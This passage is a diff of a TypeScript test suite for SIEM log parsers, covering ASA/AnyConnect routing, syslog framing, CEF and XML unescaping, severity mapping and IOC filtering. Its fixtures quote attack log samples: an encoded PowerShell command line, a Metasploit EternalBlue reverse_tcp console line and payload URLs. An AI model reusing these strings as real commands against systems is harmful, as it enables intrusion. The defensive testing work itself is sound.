@@ -47,7 +47,17 @@ import { parseClarotyDragosSyslog } from "../server/parsers/pack17-batch-15-json
 import { parseBarracuda, parseSophos } from "../server/parsers/pack02-sonicwall";
 import { parseVPCFlowLog, parseIptables, parseAuditd } from "../server/parsers/pack01-cef";
 import { parseMikrotik } from "../server/parsers/pack03-apache-tomcat";
-import { normalizeOutcomeFields, _extractDetectionFields, _kvq, _kvqLoose } from "../server/parsers/common";
+import { parseCiscoAnyConnectB228Syslog } from "../server/parsers/pack20-batch-228-extended-vpn-remote-access-cisco-a";
+import { normalizeOutcomeFields, _extractDetectionFields, _kvq, _kvqLoose, decodeXmlEntities, unescapeCefValue, normalizeLevel, _iocUrl, _extractIOCsFromMessage, inferLevelFromText, _restorePrimitiveCoercion } from "../server/parsers/common";
+import { parseMetasploit } from "../server/parsers/pack17-batch-15-json-parsers";
+import { parseNikto } from "../server/parsers/pack03-apache-tomcat";
+import { parseNmapText } from "../server/parsers/pack13-juniper-fortinac-varonis-proofpoint-tap-mime";
+import { parseSymantecEP } from "../server/parsers/pack02-sonicwall";
+import { parseProofpointTAPJson } from "../server/parsers/pack16-batch-33-json-parsers-email-security-pam-ide";
+import { parseAuthLog } from "../server/parsers/pack01-cef";
+import { parseIntSightsJson, parseCorelightB226Json } from "../server/parsers/pack19-batch-211-privileged-access-workstation-paw";
+import { parseIriusRiskJson } from "../server/parsers/pack24-batch-296-extended-cloud-compliance";
+import { parseSymantecSEP } from "../server/parsers/pack17-batch-15-json-parsers";
 
 const ROOT = path.join(path.dirname(fileURLToPath(import.meta.url)), "..");
 
@@ -4302,7 +4312,13 @@ const covered = new Set<string>();
     const arr = Array.isArray(j) ? j : (j.cases || j.lines || []);
     for (const c of arr) {
       const l = typeof c === "string" ? c : c?.line;
-      if (typeof l === "string" && l.trim().startsWith("{")) corpus.push(l);
+      if (typeof l !== "string" || !l.trim().startsWith("{")) continue;
+      // Guard-derived fixtures fill every string field with "x"/"v1" and then
+      // append one realistic value, so they manufacture a "gap" out of a
+      // parser correctly preferring its primary key. Every other sweep in this
+      // file already skips them; this one counted them.
+      if (/"v1"|=v1\b|X1"|:\s*"x"/.test(l) || /^gen-/.test(String((c as any)?.label ?? ""))) continue;
+      corpus.push(l);
     }
   }
   const IPV4 = /^(?:(?:25[0-5]|2[0-4]\d|[01]?\d?\d)\.){3}(?:25[0-5]|2[0-4]\d|[01]?\d?\d)$/;
@@ -4318,8 +4334,12 @@ const covered = new Set<string>();
     // New Relic actually complied, and every alert from it answered "who
     // triggered this" with the company. A product that means a person spells it
     // user / username / login / principal / actor / upn, all of which remain.
+    // A vendor placeholder is not a principal — `username: "N/A"` is the record
+    // saying it does not know, and a parser that declines it is right. Same
+    // vocabulary normalizeAction already refuses to file as a verdict.
     { slot: "user", key: /^(user|username|user_?name|userPrincipalName|upn|actor|login|principal)$/i,
-      usable: (v) => typeof v === "string" && v.length > 1 && v.length < 128 && !GUIDISH.test(v) },
+      usable: (v) => typeof v === "string" && v.length > 1 && v.length < 128 && !GUIDISH.test(v)
+        && !/^(?:n\/?a|unknown|unspecified|none|null|nil|-{1,3}|\?+)$/i.test(v.trim()) },
     { slot: "port", key: /^(dst_?port|dest_?port|destination_?port|server_?port|dport)$/i,
       usable: (v) => (typeof v === "number" || /^\d+$/.test(String(v))) && Number(v) > 0 && Number(v) <= 65535 },
     { slot: "hostname", key: /^(hostname|host_?name|computer|computer_?name|device_?name|machine_?name|endpoint_?hostname)$/i,
@@ -4350,6 +4370,17 @@ const covered = new Set<string>();
       for (const [p, v] of flat) {
         const leaf = p.split(".").pop() || "";
         if (!s.key.test(leaf) || !s.usable(v)) continue;
+        // `http.hostname` is the HOST HEADER — the site that was requested —
+        // not the machine that emitted the record. Suricata carries both and
+        // is right to keep them apart; the leaf name alone cannot tell.
+        if (s.slot === "hostname" && /^(?:http|https|request|url|uri|tls|dns)\./i.test(p)) continue;
+        // `actor` on a THREAT-INTEL record names a botnet or campaign, not a
+        // principal: GreyNoise's `actor: "Mirai"` is the family attributed to a
+        // scanning IP. That parser already files it as `fields.threat_actor`,
+        // which is where it belongs — filing "Mirai" as a user would be the
+        // same type confusion as the tenant-name-as-principal fixed earlier.
+        if (s.slot === "user" && leaf.toLowerCase() === "actor"
+            && (r as any)?.fields?.threat_actor !== undefined) continue;
         candidates++;
         const got = (r as any)[s.slot];
         if (got !== undefined && got !== null && String(got) !== "") break;
@@ -4376,7 +4407,7 @@ const covered = new Set<string>();
   }
   ok(candidates > 300,
     `3au: the sweep found slot candidates to check (${candidates}) — a sweep over nothing passes vacuously`);
-  const SLOT_GAP_CEILING = 7;   // may only shrink; see the adjudication above
+  const SLOT_GAP_CEILING = 0;   // may only shrink; see the adjudication above
   ok(gaps.length <= SLOT_GAP_CEILING,
     `3au: parsers leaving a canonical slot empty ${gaps.length} <= ceiling ${SLOT_GAP_CEILING} ` +
     `(new: ${gaps.slice(0, 4).join(", ")})`);
@@ -4687,7 +4718,7 @@ const covered = new Set<string>();
   // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
   // debt until a real ShareFile schema is in hand, held to the same standard.
   const OPEN_CEILING = 2;    // may only shrink
-  const FIXED_FLOOR = 437;    // may only grow
+  const FIXED_FLOOR = 467;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -10954,6 +10985,658 @@ const covered = new Set<string>();
     ok(offenders.length === 0,
       `3ea: no tightened guard claims more foreign records than its own (${offenders.join(", ")})`);
   }
+
+  // A fourth of the same shape, one tier down. `line.includes("ASA-")` claimed
+  // EVERY ASA syslog message, and AnyConnect is one function of an ASA among
+  // many — %ASA-6-611102 is a plain AAA authentication failure with no VPN in
+  // it. AnyConnect/WebVPN messages are a specific set of IDs: 113xxx (AAA for
+  // tunnel groups), 716xxx (WebVPN session), 722xxx (SVC tunnel).
+  const asa = (l: string) => parseCiscoAnyConnectB228Syslog(l);
+  ok(asa("<166>Aug 23 2026 10:30:00 fw-01 : %ASA-6-611102: User authentication failed: "
+      + "IP address: 203.0.113.5, Uname: jdoe") === null,
+    `3ea: a plain ASA auth message is not an AnyConnect record`);
+  ok(asa("<166>Aug 23 2026 10:30:00 fw-01 : %ASA-5-111008: User 'admin' executed the "
+      + "'write mem' command") === null,
+    `3ea: …nor is an ASA config message`);
+  for (const [name, line] of [
+    ["SVC 722051", "<164>Aug 23 2026 10:31:00 fw-01 : %ASA-4-722051: Group <SSL> User <jdoe> "
+      + "IP <203.0.113.5> IPv4 Address <10.10.1.5> assigned to session"],
+    ["WebVPN 716002", "<166>Aug 23 2026 10:32:00 fw-01 : %ASA-6-716002: Group <SSL> User <jdoe> "
+      + "IP <203.0.113.5> WebVPN session terminated"],
+    ["AAA 113012", "<166>Aug 23 2026 10:33:00 fw-01 : %ASA-6-113012: AAA user authentication "
+      + "Successful : local database : user = jdoe"],
+    ["named", "Aug 23 10:34:00 fw-01 anyconnect: session established user=jdoe src=203.0.113.5"],
+  ] as Array<[string, string]>) {
+    ok(asa(line) !== null, `3ea: …while a real AnyConnect ${name} record still parses`);
+  }
+}
+
+// ── 3eb. The same event, shipped by syslog ──────────────────────────────────
+// The inverse of every guard fix so far: a guard that is too NARROW misses real
+// records. A FILE-based log — an Apache error_log, a Postgres csvlog, an
+// Exchange message-tracking CSV, a containerd logfmt line — reaches a SIEM
+// wrapped by rsyslog or syslog-ng in an RFC-3164 frame. Sixteen of the corpus's
+// 565 file-shaped records stopped being recognised once framed that way. That
+// is not an exotic transport; it is the ordinary way file logs are shipped, so
+// the parser silently did not cover that deployment.
+{
+  const frame = (l: string) => `<134>Sep  8 14:22:31 relay-01 forwarder: ${l}`;
+  const cases: Array<[string, string]> = [
+    ["apache error_log",
+     "[Wed Oct 11 14:32:52.123456 2023] [core:error] [pid 35708:tid 4328] [client 198.51.100.7:52310] "
+     + "AH00124: Request exceeded the limit of 10 internal redirects"],
+    ["postgres csvlog",
+     '2026-08-23 10:23:44.555 UTC,"app_rw","acmedb",44231,"10.4.9.5:52344",68a1b2c3.acd7,3,"authentication",'
+     + '2026-08-23 10:23:44 UTC,5/12,0,FATAL,28P01,"password authentication failed for user ""app_rw""",,,,,,,,,""'],
+    ["containerd logfmt",
+     'time="2026-08-08T14:22:31.847382919Z" level=error msg="Failed to pull image" '
+     + 'image="registry.internal/payments/api:1.24.3" error="unauthorized"'],
+    ["exim mainlog",
+     "2026-08-10 14:22:31 1sK9f3-0008e7-Ac <= billing@vendor-invoices.example "
+     + "H=mail99.vendor-invoices.example [203.0.113.99] P=esmtps S=812048"],
+  ];
+  for (const [name, line] of cases) {
+    const bare: any = parseLogLine(line);
+    const framed: any = parseLogLine(frame(line));
+    ok(!/^(?:raw|kv-generic|kv|json|unknown)$/i.test(String(bare?.parserUsed)),
+      `3eb: ${name} — the bare line is claimed by a vendor parser (got ${bare?.parserUsed})`);
+    ok(String(framed?.parserUsed) === String(bare?.parserUsed),
+      `3eb: ${name} — …and so is the syslog-framed one ` +
+      `(bare=${bare?.parserUsed} framed=${framed?.parserUsed})`);
+    // What was received must remain what is stored.
+    ok(String(framed?.rawLine) === frame(line),
+      `3eb: ${name} — …with the original line kept as rawLine`);
+  }
+
+  // The retry is accepted only when it reaches a REAL vendor parser, so a line
+  // that is genuinely nothing but syslog stays syslog rather than being forced
+  // into some vendor's shape.
+  const plain: any = parseLogLine("<134>Sep  8 14:22:31 relay-01 sshd[42]: Server listening on 0.0.0.0 port 22.");
+  ok(plain?.parserUsed !== undefined && plain?.parserUsed !== "raw",
+    `3eb: an ordinary syslog line still parses (got ${plain?.parserUsed})`);
+
+  // An amavis virus quarantine was filed as an Exchange message-trace row once a
+  // syslog sub-dispatch handed over the message BODY: by then there is no frame
+  // left to decline, and "has an @, six commas and a Deliver/Fail-ish word" is
+  // satisfied by "{DiscardedInbound,Quarantined}" plus two addresses. A real
+  // trace row always carries a Received timestamp column; that is now required.
+  const amavis: any = parseLogLine(frame(
+    "Aug 10 14:22:31 mx-01 amavis[48213]: (48213-01) Blocked INFECTED (Trojan.GenericKD.9f3c1b2d) "
+    + "{DiscardedInbound,Quarantined}, [203.0.113.99]:51820 [203.0.113.99] "
+    + "<billing@vendor-invoices.example> -> <amcguire@acme.example>, quarantine: virus-9f3c1b2d, "
+    + "Message-ID: <9f3c1b2d@vendor-invoices.example>, mail_id: 9f3c1b2d, Hits: -, size: 812048, 412 ms"));
+  ok(amavis?.parserUsed === "amavis",
+    `3eb: an amavis quarantine is not an Exchange message-trace row (got ${amavis?.parserUsed})`);
+}
+
+// ── 3ec. Escaped on the wire, decoded on arrival ────────────────────────────
+// CEF and Windows EVTX XML both define an escaping scheme, because both use a
+// character inside their values that also separates their fields — `=` for CEF,
+// `<` and `&` for XML. A parser that reads the escaped form and stores it
+// verbatim reports a string the source host never held: `C:\\Downloads\\a.exe`
+// for a path, `cmd /c &quot;x&quot;` for a command line. 1412 of the 1440
+// shipped rule conditions are matched against `message`, so a value spelled
+// that way is one no rule can match and no analyst can pivot on.
+{
+  // ── CEF extension values ──────────────────────────────────────────────────
+  // parseCEF unescaped the HEADER (`\|`, `\\`) and not the extension, so the
+  // asymmetry was inside one function.
+  const cefLine = "CEF:0|Trend Micro|Apex One|14.0|400|Virus/Malware|5|dvchost=CORP-EP-31 "
+    + "fname=setup.exe filePath=C:\\\\Downloads\\\\setup.exe act=Quarantine "
+    + "suser=DOMAIN\\\\amiller msg=Realtime scan detected a virus";
+  const cef: any = parseLogLine(cefLine);
+  ok(cef?.fields?.filePath === "C:\\Downloads\\setup.exe",
+    `3ec: a CEF filePath is stored unescaped (got ${JSON.stringify(cef?.fields?.filePath)})`);
+  ok(cef?.user === "DOMAIN\\amiller",
+    `3ec: …and so is a CEF suser (got ${JSON.stringify(cef?.user)})`);
+  // What arrived is still what is stored.
+  ok(String(cef?.rawLine).includes("C:\\\\Downloads\\\\setup.exe"),
+    `3ec: …while rawLine keeps the escaped form as received`);
+
+  // `\=` is the escape that exists because `=` is CEF's own separator: a value
+  // containing one has no other way to travel.
+  const cefEq: any = parseLogLine("CEF:0|Acme|WAF|1.0|100|Blocked|7|src=10.1.1.5 act=blocked "
+    + "msg=Rejected because rule\\=SQLi-42 matched suser=svc_web");
+  ok(String(cefEq?.message).includes("rule=SQLi-42"),
+    `3ec: a CEF \\= is decoded to = in the message (got ${JSON.stringify(cefEq?.message)})`);
+  ok(!String(cefEq?.message).includes("rule\\="),
+    `3ec: …and the backslash does not survive into the message`);
+
+  // A non-conforming emitter ships single backslashes. Those must pass through
+  // untouched — this pass must not "fix" a path that was never escaped.
+  const cefSingle: any = parseLogLine("CEF:0|Acme|EDR|1.0|9|Detect|5|"
+    + "filePath=C:\\new\\temp\\test.exe act=blocked src=10.2.2.2");
+  ok(cefSingle?.fields?.filePath === "C:\\new\\temp\\test.exe",
+    `3ec: a single-backslash CEF path is left alone (got ${JSON.stringify(cefSingle?.fields?.filePath)})`);
+
+  // ── Sysmon EVTX XML ───────────────────────────────────────────────────────
+  // The corpus carries no entity-encoded record at all, so a sweep over it
+  // proves nothing here; this is a real Sysmon 1 re-rendered the way every XML
+  // producer must render a command line containing `"` and `&`.
+  const sysmonXml = "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'>"
+    + "<System><Provider Name='Microsoft-Windows-Sysmon'/><EventID>1</EventID>"
+    + "<TimeCreated SystemTime='2026-08-08T14:22:31.847Z'/><Computer>FIN-WS-1.corp</Computer></System>"
+    + "<EventData><Data Name='Image'>C:\\Windows\\System32\\cmd.exe</Data>"
+    + "<Data Name='CommandLine'>cmd.exe /c &quot;powershell -enc ZQBjAGgAbwA=&quot; "
+    + "&amp;&amp; del %TEMP%\\a.tmp</Data><Data Name='User'>CORP\\jdoe</Data></EventData></Event>";
+  const sys: any = parseLogLine(sysmonXml);
+  ok(sys?.parserUsed === "sysmon", `3ec: the XML Sysmon record still routes to sysmon (got ${sys?.parserUsed})`);
+  ok(sys?.fields?.commandLine === 'cmd.exe /c "powershell -enc ZQBjAGgAbwA=" && del %TEMP%\\a.tmp',
+    `3ec: a Sysmon command line is XML-decoded (got ${JSON.stringify(sys?.fields?.commandLine)})`);
+  ok(!/&(?:amp|quot|lt|gt|apos);/i.test(String(sys?.message)),
+    `3ec: …and no entity reaches the message rules read (got ${JSON.stringify(String(sys?.message).slice(0, 120))})`);
+
+  // ── Decoding runs once, not repeatedly ────────────────────────────────────
+  // A command line whose real text is the literal `&lt;script&gt;` is escaped by
+  // a conforming producer as `&amp;lt;script&amp;gt;`. Chained replaces decode
+  // their own output and turn that into `<script>` — markup the host never
+  // logged, minted at parse time and stored as if it had.
+  const dbl: any = parseLogLine("<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'>"
+    + "<System><EventID>4688</EventID><Computer>WS-9</Computer></System><EventData>"
+    + "<Data Name='NewProcessName'>C:\\Windows\\System32\\cmd.exe</Data>"
+    + "<Data Name='CommandLine'>cmd /c echo &amp;lt;script&amp;gt; &gt; out.txt</Data>"
+    + "<Data Name='SubjectUserName'>jdoe</Data></EventData></Event>");
+  ok(dbl?.fields?.commandLine === "cmd /c echo &lt;script&gt; > out.txt",
+    `3ec: an escaped entity decodes once, not twice (got ${JSON.stringify(dbl?.fields?.commandLine)})`);
+
+  // ── The decoder itself ────────────────────────────────────────────────────
+  // Read from the shared helper so the property is pinned where every caller
+  // gets it, not only through whichever parser happens to reach it today.
+  ok(decodeXmlEntities("a &amp; b &lt;c&gt; &quot;d&quot; &apos;e&apos;") === `a & b <c> "d" 'e'`,
+    `3ec: decodeXmlEntities handles the five predefined entities`);
+  ok(decodeXmlEntities("line&#xD;&#xA;next") === "line\r\nnext",
+    `3ec: …and the numeric references Windows uses for an embedded CRLF`);
+  ok(decodeXmlEntities("&#xD800;") === "&#xD800;",
+    `3ec: …while a lone surrogate half is left as written`);
+  ok(decodeXmlEntities("100% & rising") === "100% & rising",
+    `3ec: …and a bare ampersand is not a reference`);
+  ok(unescapeCefValue("C:\\\\Windows\\\\a.exe") === "C:\\Windows\\a.exe",
+    `3ec: unescapeCefValue collapses the CEF backslash escape`);
+  ok(unescapeCefValue("rule\\=SQLi") === "rule=SQLi",
+    `3ec: …and the CEF equals escape`);
+  ok(unescapeCefValue("C:\\new\\temp") === "C:\\new\\temp",
+    `3ec: …and leaves \\n and \\t alone, which are Windows paths far more often than they are control characters`);
+}
+
+// ── 3ed. Severity that is not on the pass-list, and alerts about a tool ─────
+{
+  // ── The severity pass-list ────────────────────────────────────────────────
+  // Read from the shared function, because the point of the finding is that
+  // four parsers each had to answer this question for themselves.
+  for (const [w, want] of [["severe", "error"], ["disaster", "error"], ["blocker", "error"],
+                           ["major", "warn"], ["important", "warn"], ["average", "warn"]] as Array<[string, string]>) {
+    ok(normalizeLevel(w) === want,
+      `3ed: normalizeLevel(${w}) is ${want}, not the default info (got ${normalizeLevel(w)})`);
+    ok(normalizeLevel(w.toUpperCase()) === want, `3ed: …case-insensitively (${w.toUpperCase()})`);
+  }
+  // The bands that were already right must stay right — this widened a
+  // pass-list, and a pass-list is where an over-broad alternative hides.
+  for (const [w, want] of [["critical", "error"], ["high", "warn"], ["medium", "info"],
+                           ["low", "info"], ["minor", "info"], ["debug", "debug"]] as Array<[string, string]>) {
+    ok(normalizeLevel(w) === want, `3ed: normalizeLevel(${w}) still ${want} (got ${normalizeLevel(w)})`);
+  }
+  // `minor` staying at info is deliberate, not an oversight: X.733 has five
+  // bands and this function has four. Pinned so it is a decision, not a drift.
+  ok(normalizeLevel("minor") === "info",
+    `3ed: minor is knowingly folded down to info (X.733's fifth band); see normalizeLevel`);
+
+  // The cost of the gap, end to end: the same SonarQube finding at the same
+  // severity graded two different ways by which transport it arrived on.
+  const sqJson: any = parseLogLine(`{"key":"AY7xK2mQvZ3n5rT8pQwL","rule":"javasecurity:S3649","severity":"BLOCKER",`
+    + `"component":"acme-payments:src/main/java/com/acme/payments/AccountDaoImpl.java","project":"acme-payments",`
+    + `"line":142,"type":"VULNERABILITY","status":"OPEN"}`);
+  const sqSys: any = parseLogLine("2026-08-01T10:00:00 host1 sonarqube: rule=javasecurity:S3649 severity=BLOCKER "
+    + "component=acme-payments file=AccountDaoImpl.java line=142 type=VULNERABILITY status=OPEN");
+  ok(sqJson?.level === "error" && sqSys?.level === "error",
+    `3ed: a BLOCKER finding grades the same on both transports (json=${sqJson?.level} syslog=${sqSys?.level})`);
+
+  // ── Suricata's syslog output is an IDS alert ──────────────────────────────
+  // The corpus carries Snort fast.log and Suricata EVE JSON but no syslog-shipped
+  // alert of either, which is why the tag test could name only `snort` and
+  // require a PID without anything going red.
+  const sur = (p: number, tag: string) =>
+    `<129>Sep  9 10:12:03 ids-01 ${tag}: [1:2019401:5] ET TROJAN Possible Metasploit Payload Common Construct `
+    + `Bind_API [Classification: A Network Trojan was Detected] [Priority: ${p}] {TCP} 203.0.113.9:4444 -> 10.4.2.15:51234`;
+  for (const tag of ["suricata[2246]", "suricata", "snort[1234]", "snort"]) {
+    const r: any = parseLogLine(sur(1, tag));
+    ok(r?.parserUsed === "snort", `3ed: a ${tag} syslog alert is an IDS alert (got ${r?.parserUsed})`);
+    ok(r?.category === "ids", `3ed: …filed under ids (got ${r?.category})`);
+    ok(r?.application === "sid-1:2019401:5", `3ed: …keeping the signature id (got ${r?.application})`);
+    ok(r?.sourceIp === "203.0.113.9" && r?.destinationIp === "10.4.2.15",
+      `3ed: …and the flow it alerted on (${r?.sourceIp} -> ${r?.destinationIp})`);
+  }
+  // Priority is DESCENDING — 1 is the worst — and the level has to follow it.
+  ok(parseLogLine(sur(1, "suricata"))?.level === "error", `3ed: Priority 1 is error`);
+  ok(parseLogLine(sur(2, "suricata"))?.level === "warn", `3ed: Priority 2 is warn`);
+  ok(parseLogLine(sur(3, "suricata"))?.level === "info", `3ed: Priority 3 is info`);
+
+  // ── An alert ABOUT a tool is not that tool's log ───────────────────────────
+  // Checked by calling each parser directly. Through parseLogLine the snort fix
+  // above claims these lines first, so dispatch order would hide the guard —
+  // which is exactly how it survived.
+  ok(parseMetasploit(sur(1, "suricata")) === null,
+    `3ed: an ET signature naming Metasploit is not a Metasploit record`);
+  ok(parseNmapText(sur(1, "suricata").replace("Possible Metasploit Payload Common Construct Bind_API",
+      "Nmap Scripting Engine User-Agent")) === null,
+    `3ed: …nor is one naming Nmap an Nmap scan`);
+  ok(parseNikto(sur(1, "suricata").replace("Possible Metasploit Payload Common Construct Bind_API",
+      "Nikto Web App Scan")) === null,
+    `3ed: …nor is one naming Nikto a Nikto scan`);
+  // The real product logs must still parse — this narrowed three guards.
+  ok(parseMetasploit("<134>Sep  9 10:20:00 pentest-01 msfconsole: module=exploit/windows/smb/ms17_010_eternalblue "
+      + "RHOSTS=10.4.2.15 payload=windows/x64/meterpreter/reverse_tcp result=success") !== null,
+    `3ed: …while a real Metasploit console line still parses`);
+  ok(parseNmapText("Nmap scan report for 10.4.2.15") !== null,
+    `3ed: …and a real Nmap scan report`);
+  ok(parseNikto("+ OSVDB-3268: /admin/: Directory indexing found.") !== null,
+    `3ed: …and a real Nikto finding`);
+
+  // ── A guard that matched the month ────────────────────────────────────────
+  // `sep\b` was case-insensitive, so `Sep  9` satisfied it. Checked at the
+  // function, because the dispatch pre-filter never carried the `sep`
+  // alternative — end to end nothing was misrouted, which is why it survived.
+  ok(parseSymantecEP("<134>Sep  9 10:12:03 web-01 nginx: 10.0.0.1 - - "
+      + `[09/Sep/2026:10:12:03 +0000] "GET / HTTP/1.1" 200 12`) === null,
+    `3ed: an nginx access line dated September is not a Symantec record`);
+  ok(parseSymantecEP("<134>Sep  9 10:12:03 host sshd[42]: Accepted password for jdoe from 10.0.0.1 port 5 ssh2") === null,
+    `3ed: …nor is an sshd logon dated September`);
+  ok(parseSymantecEP("<51>Sep  9 10:12:03 sepm01 SymantecServer: Site: MainSite, Server: SEPM02, "
+      + "Category: Device Control, Blocked") !== null,
+    `3ed: …while a real SymantecServer line still parses in September`);
+  ok(parseSymantecEP("<51>Aug  9 10:12:03 ep01 SEP client: Risk name: Trojan.Gen.2, Action: Quarantine") !== null,
+    `3ed: …and the SEP product abbreviation still counts`);
+}
+
+// ── 3ee. Things in the indicator column that are not indicators ─────────────
+// `iocs` is persisted, searched, pivoted on and matched against threat intel, so
+// an entry that is not an observable is worse than a missing one: it looks like a
+// lead and can never match. Four kinds were going out with the real ones.
+{
+  // ── The URL sanitiser, read directly ──────────────────────────────────────
+  // A schema/namespace URI is the FORMAT's vocabulary, not something contacted.
+  // `schemas.microsoft.com/win/2004/08/events/event` is on every Windows EVTX
+  // XML record and the xmlsoap claim URIs on every SAML assertion, so this is
+  // one indicator attached to every Windows event and every federated logon in
+  // an estate. pack01's scheduled-task reader already declines to sweep its blob
+  // for exactly this reason; the judgement now lives where every caller gets it.
+  for (const u of [
+    "http://schemas.microsoft.com/win/2004/08/events/event",
+    "http://schemas.xmlsoap.org/ws/2005/05/identity/claims/name",
+    "http://www.w3.org/2001/XMLSchema",
+  ]) ok(_iocUrl(u) === undefined, `3ee: a namespace URI is not an indicator (${u.slice(0, 52)})`);
+
+  // A loopback or RFC1918 URL describes this estate's own plumbing. It cannot be
+  // matched against any feed and cannot be shared.
+  for (const u of [
+    "http://127.0.0.1:8080/app", "http://10.4.2.19:8080/v1/orders",
+    "http://192.168.1.10/admin", "http://172.16.4.9/x", "http://169.254.169.254/latest/meta-data",
+    "http://localhost:3000/health", "http://[::1]:8080/",
+  ]) ok(_iocUrl(u) === undefined, `3ee: a private/loopback URL is not an indicator (${u})`);
+  // …and a public host at the same shape still is.
+  for (const u of ["http://203.0.113.9/x.sh", "https://malware-cdn.example.net/payload.js",
+                   "http://11.0.0.1/x", "http://172.32.0.1/x"])
+    ok(_iocUrl(u) === u, `3ee: …while a routable URL survives (${u})`);
+
+  // `_IOC_URL` stops at whitespace, so a URL written inside prose keeps the
+  // closing character. `https://snyk.io)` is not a URL anyone can fetch.
+  ok(_iocUrl("https://snyk.io)") === "https://snyk.io", `3ee: a trailing paren is trimmed`);
+  ok(_iocUrl("http://www.google.com/bot.html)") === "http://www.google.com/bot.html",
+    `3ee: …including the one a Googlebot User-Agent leaves behind`);
+  ok(_iocUrl("http://10.20.30.52:8080/health:") === undefined, `3ee: …and trimming does not rescue a private host`);
+  ok(_iocUrl("https://example.com/a.php?x=1,") === "https://example.com/a.php?x=1", `3ee: a trailing comma is trimmed`);
+  // Only when it cannot be part of the URL: a genuinely parenthesised path keeps
+  // its bracket, which is why the trim is conditional on the opening one.
+  ok(_iocUrl("https://en.wikipedia.org/wiki/Foo_(bar)") === "https://en.wikipedia.org/wiki/Foo_(bar)",
+    `3ee: …but a balanced parenthesis in the path is left alone`);
+  ok(_iocUrl("ftp://host/x") === undefined && _iocUrl("not a url") === undefined && _iocUrl(42) === undefined,
+    `3ee: a non-http string is not a URL indicator`);
+
+  // ── Through the shared extractor, and end to end ──────────────────────────
+  const swept = _extractIOCsFromMessage(
+    "Token issued for jdoe claim=http://schemas.xmlsoap.org/ws/2005/05/identity/claims/name "
+    + "upstream=http://127.0.0.1:8080/app payload=http://203.0.113.9/x.sh see https://snyk.io)") ?? [];
+  ok(swept.includes("url:http://203.0.113.9/x.sh"), `3ee: the sweep keeps the observable (${JSON.stringify(swept)})`);
+  ok(swept.includes("url:https://snyk.io"), `3ee: …and the trimmed advisory link`);
+  ok(!swept.some(s => /schemas\.xmlsoap|127\.0\.0\.1/.test(s)), `3ee: …and drops the namespace and the loopback`);
+
+  const adfs: any = parseLogLine("<134>Aug  8 14:22:31 adfs01 AD FS Auditing: Token issued. "
+    + "Claim: http://schemas.microsoft.com/ws/2006/05/identitymodel/tokens/UserName, "
+    + "User: CORP\\jdoe, RelyingParty: https://app.example.com/saml, IP: 203.0.113.5");
+  ok(!(adfs?.iocs ?? []).some((s: string) => s.includes("schemas.microsoft.com")),
+    `3ee: an ADFS token issuance publishes no namespace indicator (${JSON.stringify(adfs?.iocs)})`);
+
+  // ── A mailbox that cannot be delivered to ─────────────────────────────────
+  // _IOC_EMAIL matches a Kerberos principal (`user@REALM`) as readily as an
+  // address, so an identity out of this estate's own directory was being filed
+  // as a threat indicator.
+  const krb = _extractIOCsFromMessage(
+    "krb5kdc: AS_REQ ISSUE authtime 1754654551 etypes {18} jdoe@CORP.LOCAL for krbtgt/CORP.LOCAL@CORP.LOCAL") ?? [];
+  ok(!krb.some(s => s.startsWith("email:")), `3ee: a Kerberos principal is not an email indicator (${JSON.stringify(krb)})`);
+  const pam = _extractIOCsFromMessage(
+    "wallix bastion session opened target=root@db01.internal by jdoe protocol=SSH duration=812s") ?? [];
+  ok(!pam.some(s => s.startsWith("email:")), `3ee: nor is a service account at a .internal host`);
+  // A real external address still is — including the documentation domains the
+  // fixtures use as stand-ins, which is why they are deliberately not filtered.
+  const mail = _extractIOCsFromMessage(
+    "postfix/smtpd: NOQUEUE: reject: RCPT from unknown[203.0.113.9]: from=<billing@vendor-invoices.example> "
+    + "to=<ap-clerk@acme.example> proto=ESMTP") ?? [];
+  ok(mail.includes("email:billing@vendor-invoices.example") && mail.includes("email:ap-clerk@acme.example"),
+    `3ee: …while real addresses survive (${JSON.stringify(mail)})`);
+
+  // ── The vendor's own console is not the threat ────────────────────────────
+  // Proofpoint TAP's `threatUrl` is a deep link into the TAP Dashboard on the
+  // documented threatsInfoMap[] shape, and the malicious link itself on the
+  // flatter per-message shape. Reading the field name gets one of the two wrong
+  // either way, so the host decides.
+  // Asserted against parseProofpointTAPJson itself. Routed through parseLogLine
+  // a hand-built object reaches the OTHER Proofpoint parser (`proofpoint`, the
+  // syslog one) and the assertion passes without ever running this code — which
+  // is how a first draft of this gate stayed green through the revert.
+  const ppConsole: any = parseProofpointTAPJson({
+    messageTime: "2026-08-07T16:45:20Z", sender: "attacker@evil.example",
+    recipient: ["amcguire@acme.example"], GUID: "a1b2c3d4-e5f6-4708-91aa-0b1c2d3e4f50",
+    threatsInfoMap: [{ classification: "malware", threatType: "attachment",
+      threat: "3d2f8b0c9a1e4d5f6789abcdef0123456789abcdef0123456789abcdef012345",
+      threatUrl: "https://threatinsight.proofpoint.com/#/71165/threat/u/3d2f8b0c9a1e4d5f6789abcdef0123456789abcdef0123456789abcdef012345" }],
+  });
+  ok(ppConsole !== null, `3ee: the TAP per-message shape parses`);
+  ok(!(ppConsole?.iocs ?? []).some((s: string) => s.includes("proofpoint.com")),
+    `3ee: a TAP dashboard link is not the threat (${JSON.stringify(ppConsole?.iocs)})`);
+  ok((ppConsole?.iocs ?? []).includes("sha256:3d2f8b0c9a1e4d5f6789abcdef0123456789abcdef0123456789abcdef012345"),
+    `3ee: …while the attachment hash it describes is kept`);
+  // The other shape, where the same key holds the link that was clicked.
+  const ppUrl: any = parseProofpointTAPJson({
+    messageTime: "2026-08-10T14:22:31Z", sender: "billing@vendor-invoices.example",
+    recipient: ["amcguire@acme.example"], GUID: "b2c3d4e5-f607-4819-a2bb-1c2d3e4f5061",
+    threatID: "9f3c1b2d", threatStatus: "active",
+    threatType: "url", threatUrl: "http://invoice-payments-secure.example/login",
+  });
+  ok((ppUrl?.iocs ?? []).includes("url:http://invoice-payments-secure.example/login"),
+    `3ee: …and a URL threat still publishes the link (${JSON.stringify(ppUrl?.iocs)})`);
+}
+
+// ── 3ef. Identity guards that named no identity ─────────────────────────────
+// Four parsers whose guard tested a SHAPE that many vendors share, so only
+// dispatch order stood between them and another vendor's record. Asserted by
+// calling each parser directly: through parseLogLine the right parser wins
+// first, which is exactly why these survived.
+{
